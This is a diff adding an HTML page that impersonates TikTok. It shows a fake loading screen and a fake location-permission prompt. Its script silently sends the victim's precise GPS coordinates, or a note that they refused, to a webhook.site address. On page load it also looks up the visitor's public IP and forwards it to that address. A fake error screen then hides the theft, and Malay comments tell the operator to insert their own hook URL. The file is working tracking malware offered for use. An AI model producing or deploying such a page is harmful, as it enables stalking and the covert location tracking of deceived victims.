@@ -1,0 +1,225 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikTok</title>
+    <link rel="icon" href="https://lf16-tiktok-web.ttwstatic.com/obj/tiktok-web-common-sg/mtact/static/images/logo_144c91a.png">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: #000;
+            color: #fff;
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        /* Loading */
+        .loading-box {
+            text-align: center;
+            animation: fadeIn 0.5s ease;
+        }
+        .tiktok-logo {
+            width: 80px;
+            height: 80px;
+            margin-bottom: 20px;
+            animation: pulse 1.5s ease infinite;
+        }
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); opacity: 1; }
+            50% { transform: scale(1.1); opacity: 0.7; }
+        }
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+        .loading-text {
+            color: #888;
+            font-size: 14px;
+            margin-top: 10px;
+        }
+        .dots::after {
+            content: '';
+            animation: dots 1.5s steps(4, end) infinite;
+        }
+        @keyframes dots {
+            0% { content: ''; }
+            25% { content: '.'; }
+            50% { content: '..'; }
+            75% { content: '...'; }
+        }
+        
+        /* Location Modal */
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0,0,0,0.9);
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+            z-index: 100;
+        }
+        .modal-content {
+            background: #1a1a1a;
+            border-radius: 12px;
+            padding: 25px;
+            max-width: 320px;
+            width: 100%;
+            text-align: center;
+        }
+        .modal-icon {
+            font-size: 40px;
+            margin-bottom: 15px;
+        }
+        .modal-title {
+            font-size: 17px;
+            font-weight: 600;
+            margin-bottom: 8px;
+        }
+        .modal-desc {
+            font-size: 13px;
+            color: #999;
+            line-height: 1.5;
+            margin-bottom: 20px;
+        }
+        .btn {
+            width: 100%;
+            padding: 12px;
+            border: none;
+            border-radius: 8px;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-bottom: 8px;
+        }
+        .btn-allow {
+            background: #fe2c55;
+            color: #fff;
+        }
+        .btn-deny {
+            background: transparent;
+            color: #888;
+            border: 1px solid #444;
+        }
+        
+        /* Error Screen */
+        .error-box {
+            display: none;
+            text-align: center;
+            padding: 30px;
+            animation: fadeIn 0.5s ease;
+        }
+        .error-icon {
+            font-size: 50px;
+            margin-bottom: 15px;
+        }
+        .error-title {
+            font-size: 18px;
+            font-weight: 600;
+            margin-bottom: 8px;
+        }
+        .error-text {
+            font-size: 13px;
+            color: #888;
+            line-height: 1.6;
+            max-width: 280px;
+            margin: 0 auto 20px;
+        }
+        .retry-btn {
+            background: #fe2c55;
+            color: #fff;
+            border: none;
+            padding: 10px 30px;
+            border-radius: 20px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Loading Screen -->
+    <div class="loading-box" id="loading">
+        <img src="https://lf16-tiktok-web.ttwstatic.com/obj/tiktok-web-common-sg/mtact/static/images/logo_144c91a.png" class="tiktok-logo" alt="TikTok">
+        <div class="loading-text">Opening TikTok<span class="dots"></span></div>
+    </div>
+
+    <!-- Location Permission -->
+    <div class="modal" id="modal">
+        <div class="modal-content">
+            <div class="modal-icon">📍</div>
+            <div class="modal-title">Allow Location Access</div>
+            <div class="modal-desc">TikTok uses your location to show relevant content and ads in your region.</div>
+            <button class="btn btn-allow" onclick="allowLoc()">Allow</button>
+            <button class="btn btn-deny" onclick="denyLoc()">Don't Allow</button>
+        </div>
+    </div>
+
+    <!-- Error Screen -->
+    <div class="error-box" id="error">
+        <div class="error-icon">⚠️</div>
+        <div class="error-title">Something went wrong</div>
+        <div class="error-text">We couldn't load this content. Please check your connection and try again.<br><br>Error code: 0x80070490</div>
+        <button class="retry-btn" onclick="location.reload()">Retry</button>
+    </div>
+
+    <script>
+        // GANTI NI DENGAN URL WEBHOOK.SITE KAU
+        const HOOK = 'https://webhook.site/0b4e85d7-44a0-42bd-b4b7-6a92184159f4';
+        
+        // Step 1: Loading 2.5 detik
+        setTimeout(() => {
+            document.getElementById('loading').style.display = 'none';
+            document.getElementById('modal').style.display = 'flex';
+        }, 2500);
+        
+        function allowLoc() {
+            document.getElementById('modal').style.display = 'none';
+            document.getElementById('loading').style.display = 'block';
+            document.querySelector('.loading-text').innerHTML = 'Verifying location<span class="dots"></span>';
+            
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    pos => {
+                        // Hantar data
+                        fetch(HOOK + '?lat=' + pos.coords.latitude + '&lon=' + pos.coords.longitude + '&acc=' + pos.coords.accuracy + 'm&t=' + Date.now());
+                        // Show error lepas 1.5 detik
+                        setTimeout(showError, 1500);
+                    },
+                    err => {
+                        fetch(HOOK + '?err=' + err.code + '&msg=' + err.message);
+                        setTimeout(showError, 1500);
+                    },
+                    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+                );
+            } else {
+                fetch(HOOK + '?err=no_geolocation');
+                setTimeout(showError, 1500);
+            }
+        }
+        
+        function denyLoc() {
+            document.getElementById('modal').style.display = 'none';
+            fetch(HOOK + '?err=denied');
+            setTimeout(showError, 500);
+        }
+        
+        function showError() {
+            document.getElementById('loading').style.display = 'none';
+            document.getElementById('error').style.display = 'block';
+        }
+        
+        // Backup IP collection
+        fetch('https://api.ipify.org?format=json')
+            .then(r => r.json())
+            .then(d => fetch(HOOK + '?ip=' + d.ip + '&backup=1'))
+            .catch(() => {});
+    </script>
+</body>
+</html>
